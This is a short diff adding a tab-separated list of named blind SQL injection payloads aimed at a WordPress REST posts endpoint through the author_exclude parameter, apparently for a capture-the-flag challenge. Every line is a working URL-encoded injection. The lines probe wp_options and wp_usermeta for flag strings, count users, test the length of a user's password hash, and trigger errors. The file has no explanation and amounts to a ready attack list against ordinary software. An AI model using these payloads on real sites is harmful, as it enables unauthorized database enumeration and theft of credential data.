@@ -1,0 +1,9 @@
+o_isctf	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_value%20LIKE%20'%25ISCTF%25')%3E0--%20-
+o_flag2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_value%20LIKE%20'%25flag%7B%25')%3E0--%20-
+u_pw	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20user_pass%20FROM%20wp_users%20LIMIT%201))%3E0--%20-
+u_cnt	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_users)%3E0--%20-
+u_cnt2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_users)%3E1--%20-
+um_isctf	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_usermeta%20WHERE%20meta_value%20LIKE%20'%25ISCTF%25')%3E0--%20-
+opt_cnt	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options)%3E%3D180--%20-
+err1	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%201%20FROM%20DUAL)%3D1--%20-
+err2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%201%20FROM%20nosuchtable)%3D1--%20-
